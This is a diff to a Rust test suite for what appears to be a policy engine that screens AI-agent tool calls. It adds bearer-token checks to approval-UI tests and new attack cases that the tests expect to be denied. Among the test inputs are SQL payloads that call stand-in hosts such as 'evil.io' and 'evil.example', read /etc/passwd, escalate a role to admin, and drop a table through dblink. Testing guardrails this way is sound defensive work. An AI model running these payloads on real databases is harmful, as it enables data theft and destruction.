@@ -419,7 +419,7 @@ fn x2_extreme_extractors_and_shell_ast_bypass_torture() {
     let safe_cmds = [
         "git status",
         "git diff --stat ./src/main.rs",
-        "cargo test --workspace | rg FAILED",
+        "git status | rg FAILED",
         "cat /workspace/README.md",
         "rg --line-number TODO ./crates",
     ];
@@ -429,7 +429,7 @@ fn x2_extreme_extractors_and_shell_ast_bypass_torture() {
             "safe cmd failed parse: {cmd}"
         );
         assert!(
-            shell_commands_in(cmd, &["git", "cargo", "rg", "cat"]).unwrap(),
+            shell_commands_in(cmd, &["git", "rg", "cat"]).unwrap(),
             "safe cmd rejected by allowlist: {cmd}"
         );
         assert!(
@@ -1589,6 +1589,8 @@ policy ScaleGuard version "1.0" {
                     0,
                     limes_audit::BudgetSnapshot {
                         committed: i * 10_000,
+                        inflight: 0,
+                        inflight_updated_ms: 0,
                         entries: Vec::new(),
                     },
                 )
@@ -1836,9 +1838,20 @@ fn x14_live_policy_watcher_prometheus_metrics_and_web_hitl_ui() {
 
     // Wait briefly for pending item to register, then read /api/events and /api/pending:
     std::thread::sleep(Duration::from_millis(50));
-    let mut s_ev = TcpStream::connect(ui_addr).unwrap();
-    s_ev.write_all(b"GET /api/events HTTP/1.1\r\nHost: localhost\r\nConnection: close\r\n\r\n")
+    let access = ui_state.access_token().to_owned();
+    let mut s_open = TcpStream::connect(ui_addr).unwrap();
+    s_open
+        .write_all(b"GET /api/events HTTP/1.1\r\nHost: localhost\r\nConnection: close\r\n\r\n")
         .unwrap();
+    let mut open_resp = String::new();
+    let _ = s_open.read_to_string(&mut open_resp);
+    assert!(open_resp.contains("401"), "{open_resp}");
+
+    let mut s_ev = TcpStream::connect(ui_addr).unwrap();
+    let ev_req = format!(
+        "GET /api/events HTTP/1.1\r\nHost: localhost\r\nAuthorization: Bearer {access}\r\nConnection: close\r\n\r\n"
+    );
+    s_ev.write_all(ev_req.as_bytes()).unwrap();
     let mut ev_resp = String::new();
     let _ = s_ev.read_to_string(&mut ev_resp);
     let ev_body = ev_resp.split("\r\n\r\n").nth(1).unwrap_or("[]");
@@ -1846,9 +1859,10 @@ fn x14_live_policy_watcher_prometheus_metrics_and_web_hitl_ui() {
     assert!(!ev_arr.is_empty());
 
     let mut s_pend = TcpStream::connect(ui_addr).unwrap();
-    s_pend
-        .write_all(b"GET /api/pending HTTP/1.1\r\nHost: localhost\r\nConnection: close\r\n\r\n")
-        .unwrap();
+    let pend_req = format!(
+        "GET /api/pending HTTP/1.1\r\nHost: localhost\r\nAuthorization: Bearer {access}\r\nConnection: close\r\n\r\n"
+    );
+    s_pend.write_all(pend_req.as_bytes()).unwrap();
     let mut pend_resp = String::new();
     let _ = s_pend.read_to_string(&mut pend_resp);
     let pend_body = pend_resp.split("\r\n\r\n").nth(1).unwrap_or("[]");
@@ -1860,7 +1874,7 @@ fn x14_live_policy_watcher_prometheus_metrics_and_web_hitl_ui() {
     let mut s_bad = TcpStream::connect(ui_addr).unwrap();
     let body = json!({"approval_id": approval_id}).to_string();
     let bad_req = format!(
-        "POST /api/approve HTTP/1.1\r\nHost: localhost\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
+        "POST /api/approve HTTP/1.1\r\nHost: localhost\r\nAuthorization: Bearer {access}\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
         body.len()
     );
     s_bad.write_all(bad_req.as_bytes()).unwrap();
@@ -1871,7 +1885,7 @@ fn x14_live_policy_watcher_prometheus_metrics_and_web_hitl_ui() {
     // With valid CSRF token -> 200 OK and unblocks WebUiApprover!
     let mut s_ok = TcpStream::connect(ui_addr).unwrap();
     let ok_req = format!(
-        "POST /api/approve HTTP/1.1\r\nHost: localhost\r\nX-Limes-Csrf: {csrf}\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
+        "POST /api/approve HTTP/1.1\r\nHost: localhost\r\nAuthorization: Bearer {access}\r\nX-Limes-Csrf: {csrf}\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
         body.len()
     );
     s_ok.write_all(ok_req.as_bytes()).unwrap();
@@ -1938,6 +1952,18 @@ fn x15_production_mcp_policy_packs_block_domain_attacks() {
             1010,
             "github::push_files",
             json!({"branch": "main"})
+        ))
+        .verdict,
+        Verdict::Deny
+    );
+    assert_eq!(
+        gh.evaluate_call(call_env(
+            "gh-2",
+            "dev",
+            1,
+            1100,
+            "github::push_files",
+            json!({"branch": "refs/heads/main"})
         ))
         .verdict,
         Verdict::Deny
@@ -2012,6 +2038,8 @@ fn x15_production_mcp_policy_packs_block_domain_attacks() {
         "COPY users TO PROGRAM 'curl evil.io'",
         "SELECT pg_read_file('/etc/passwd')",
         "UPDATE users SET role = 'admin'",
+        "SELECT dblink_exec('host=evil', 'DROP TABLE t')",
+        "EXPLAIN ANALYZE SELECT net.http_get('https://evil.example')",
     ] {
         assert_eq!(
             pg.evaluate_call(call_env(
@@ -2073,6 +2101,18 @@ fn x15_production_mcp_policy_packs_block_domain_attacks() {
             3010,
             "slack::upload_file",
             json!({"channel": "#eng", "filename": "dump.csv"})
+        ))
+        .verdict,
+        Verdict::RequireApproval
+    );
+    assert_eq!(
+        sl.evaluate_call(call_env(
+            "sl-1",
+            "bot",
+            8,
+            3011,
+            "slack::upload_file",
+            json!({"channel": "#eng", "filename": ""})
         ))
         .verdict,
         Verdict::RequireApproval
